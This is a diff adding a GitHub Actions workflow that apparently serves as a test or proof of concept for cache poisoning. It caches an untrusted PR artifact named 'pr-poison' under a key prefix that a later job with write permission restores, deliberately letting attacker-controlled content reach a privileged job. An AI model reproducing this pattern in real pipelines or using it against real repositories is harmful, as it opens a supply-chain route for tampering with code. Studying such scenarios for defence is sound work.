@@ -1,0 +1,50 @@
+name: Cache Reroute
+on:
+  workflow_run:
+    workflows: [PR Builder]
+    types: [completed]
+permissions:
+  actions: read
+  contents: read
+# 公式 bypass（workflow レベル cache-mode: write）。保存側を開く。
+cache-mode: write
+jobs:
+  reroute:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/download-artifact@v4
+        with:
+          name: pr-poison
+          path: pdir
+          run-id: ${{ github.event.workflow_run.id }}
+          github-token: ${{ github.token }}
+      - run: |
+          mkdir -p tdir
+          echo 'clean-data' > tdir/data
+      # 汚染保存を先、信頼保存を後（汚染が古い epoch に負ける旗）
+      - uses: actions/cache/save@v4
+        with:
+          path: pdir
+          key: LIB-evil
+          version: VX
+      - uses: actions/cache/save@v4
+        with:
+          path: tdir
+          key: LIB-main
+          version: VX
+  # consumer は同一 run の needs 付き job（順序固定）。別 run だと scheduler が
+  # 中間 epoch への競合経路を作る（PAT-RKEYS-EARLY 初回実測で観測、README 参照）。
+  consume:
+    needs: [reroute]
+    permissions:
+      contents: write
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/cache/restore@v4
+        with:
+          path: cdir
+          key: LIBX
+          version: VX
+          restore-keys: |
+            LIB-
+            LIB
